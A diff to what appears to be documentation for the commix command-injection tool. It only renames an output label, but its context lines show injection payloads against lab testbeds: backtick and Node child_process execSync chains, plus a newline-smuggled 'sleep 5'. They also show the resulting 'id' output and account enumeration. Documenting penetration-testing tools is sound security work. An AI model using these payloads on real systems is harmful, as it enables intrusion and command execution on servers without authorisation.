@@ -2188,7 +2188,7 @@ python commix.py \
 ```text
 [info] Testing connection to the target URL.
 [info] Checking whether some kind of WAF/IPS is protecting the target.
-[info] Heuristic (basic) test shows that GET parameter 'addr' might be injectable (identified command shell: 'POSIX').
+[info] Heuristic (basic) test shows that GET parameter 'addr' might be injectable (identified Command shell type: 'POSIX').
 [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
 ```
 
@@ -2422,7 +2422,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 **PoC (verified against `http://localhost:8081`):** every check runs in one pass - the environment, the operating system, the account the commands run as, the hostname, then every account and what each one can do. Trimmed to the shape of it; the accounts run to 21 here:
 ```text
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 Operating system: 'Linux Ubuntu 14.04 x86_64'
 Current user: 'www-data'
 Hostname: 'b43fb2270d15'
@@ -2731,7 +2731,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 ```text
 [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [warning] The registry access options only apply to a Windows target, so they are skipped here.
 ```
 
@@ -3162,7 +3162,7 @@ Parameter: user (POST)
  * Type: Classic code injection
  * Payload: test'+`echo PKRZML`+`echo $((66+44))`+`echo PKRZML`+`echo PKRZML`+'
 Web application technology: 'Apache 2.4.7, RB'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
@@ -3182,7 +3182,7 @@ Parameter: user (POST)
  * Technique: Results-based
  * Type: Classic code injection
  * Payload: test'+require("child_process").execSync("echo UECZOO").toString()+require("child_process").execSync("echo $((97+84))").toString()+require("child_process").execSync("echo UECZOO").toString()+require("child_process").execSync("echo UECZOO").toString()+'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 [info] Executing operating system command: 'id'.
 Execution output: 'uid=0(root) gid=0(root) groups=0(root),0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)'
 ```
@@ -4185,7 +4185,7 @@ Parameter: ip (POST)
  * Payload: 127.0.0.1\nsleep 5
 [09:58:55] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell: 'POSIX'
+Command shell type: 'POSIX'
 ```
 
 ### Skip parameters with empty values during injection tests
